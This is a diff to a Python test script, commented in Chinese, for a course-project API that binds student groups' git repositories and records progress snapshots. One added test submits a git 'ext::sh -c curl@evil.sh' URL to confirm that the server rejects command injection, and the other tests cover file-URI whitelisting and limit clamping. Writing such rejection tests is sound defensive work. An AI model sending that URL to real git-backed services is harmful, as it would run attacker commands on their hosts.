@@ -81,6 +81,11 @@ HX = _login("stu201", "Stu@1234")  # G02 组长
 
 r = client.post("/api/v1/progress/1/refresh", headers=H)
 check("未绑定仓库刷新 400", r.status_code == 400)
+r = client.post(
+    "/api/v1/progress/1/repo", headers=H,
+    json={"repo_url": "ext::sh -c curl@evil.sh"},
+)
+check("恶意协议 URL 绑定 400（命令注入防护）", r.status_code == 400, r.text[:80])
 r = client.post("/api/v1/progress/1/repo", headers=HX, json={"repo_url": "https://x.com/a/b.git"})
 check("跨组绑定 404", r.status_code == 404)
 r = client.get("/api/v1/progress/1", headers=HX)
@@ -93,11 +98,14 @@ if not _git_available():
 
 repo_path = os.path.join(_tmpdir, "demo_repo")
 _make_local_repo(repo_path)
+from pathlib import Path as _Path  # noqa: E402
 
-r = client.post("/api/v1/progress/1/repo", headers=H, json={"repo_url": repo_path})
+repo_uri = _Path(repo_path).as_uri()  # file:///…，白名单内
+
+r = client.post("/api/v1/progress/1/repo", headers=H, json={"repo_url": repo_uri})
 check("组长绑定仓库", r.status_code == 200)
 r = client.get("/api/v1/progress/1", headers=H2)
-check("组内共享可见 repo_url", r.status_code == 200 and r.json()["repo_url"] == repo_path)
+check("组内共享可见 repo_url", r.status_code == 200 and r.json()["repo_url"] == repo_uri)
 
 r = client.post("/api/v1/progress/1/refresh", headers=H2)
 check("组员刷新生成快照", r.status_code == 200, r.text[:120])
@@ -115,10 +123,15 @@ check("历史快照 2 条", len(r.json()["history"]) == 2)
 
 bad_path = os.path.join(_tmpdir, "not_a_repo")
 os.makedirs(bad_path, exist_ok=True)
-r = client.post("/api/v1/progress/1/repo", headers=H, json={"repo_url": bad_path})
+r = client.post("/api/v1/progress/1/repo", headers=H, json={"repo_url": _Path(bad_path).as_uri()})
 check("绑定非 git 目录后刷新 400", client.post(
     "/api/v1/progress/1/refresh", headers=H).status_code == 400)
-client.post("/api/v1/progress/1/repo", headers=H, json={"repo_url": repo_path})  # 恢复
+client.post("/api/v1/progress/1/repo", headers=H, json={"repo_url": repo_uri})  # 恢复
+
+r = client.get("/api/v1/progress/1", params={"limit": 1}, headers=H)
+check("limit=1 只返回 1 条历史", len(r.json()["history"]) == 1)
+r = client.get("/api/v1/progress/1", params={"limit": 500}, headers=H)
+check("超限 limit 正常钳制返回", r.status_code == 200 and len(r.json()["history"]) >= 2)
 
 print("\n[3] LLM 融合层（mock chat_once）")
 import app.api.progress as progress_module  # noqa: E402
